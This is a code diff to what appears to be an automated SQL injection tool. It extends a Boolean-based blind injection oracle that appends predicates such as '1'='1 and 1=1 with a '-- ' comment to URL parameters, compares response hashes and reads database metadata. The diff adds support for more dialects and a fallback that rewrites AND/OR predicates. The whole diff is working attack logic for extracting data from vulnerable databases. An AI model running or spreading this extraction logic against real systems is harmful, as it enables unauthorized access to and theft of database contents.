@@ -1964,11 +1964,26 @@ def _generic_boolean_scalar_extractor(
     *, request_budget: int = 1200,
 ) -> tuple[Callable[[str], bool], Callable[[str, int, str, str], str]]:
     """Create a dialect-agnostic Boolean oracle and bounded scalar reader."""
+    from swarm.engines.sql.dbms import get_boolean_metadata_profiles
+
     allowed = {(yes, no) for _name, yes, no in _boolean_pairs(context, None)}
+    for profile in get_boolean_metadata_profiles():
+        allowed.update(
+            (yes, no) for _name, yes, no in _boolean_pairs(context, profile.key)
+        )
     if (true_suffix, false_suffix) not in allowed:
-        raise ValueError("Persisted Boolean syntax is not a supported generic predicate pair.")
+        raise ValueError("Persisted Boolean syntax is not a registered dialect predicate pair.")
     literal = next((value for value in ("'1'='1", '"1"="1', "1=1") if value in true_suffix), None)
-    if literal is None:
+
+    def build_predicate_suffix(predicate: str) -> str:
+        if literal is not None:
+            return true_suffix.replace(literal, f"({predicate})", 1)
+        true_left, _, true_right = true_suffix.rpartition("=")
+        false_left, _, false_right = false_suffix.rpartition("=")
+        if true_left == false_left and true_right == "1" and false_right == "2":
+            operator = re.match(r"(?is)^(.*\\b(?:AND|OR)\\s+)", true_left)
+            if operator is not None:
+                return operator.group(1) + f"({predicate})"
         raise ValueError("Persisted Boolean syntax cannot accept generic scalar predicates.")
     true_hash = _digest(baseline, selected, selected)
     control_hashes = []
@@ -1996,7 +2011,7 @@ def _generic_boolean_scalar_extractor(
         for _ in range(2):
             if used >= request_budget:
                 raise ValueError("Boolean metadata request budget exhausted.")
-            candidate = selected + true_suffix.replace(literal, f"({predicate})", 1) + "-- "
+            candidate = selected + build_predicate_suffix(predicate) + "-- "
             observed = request(_make_url(url, parameter, candidate))
             used += 1
             report(candidate, used, observed)
@@ -2074,8 +2089,6 @@ def enumerate_boolean_current_database(
             raise ValueError("Boolean metadata request budget exhausted.")
         requests_used[0] += 1
         return request(candidate_url)
-
-    from swarm.engines.sql.dbms import get_boolean_metadata_profiles
 
     for profile in get_boolean_metadata_profiles():
         remaining_budget = request_budget - requests_used[0]
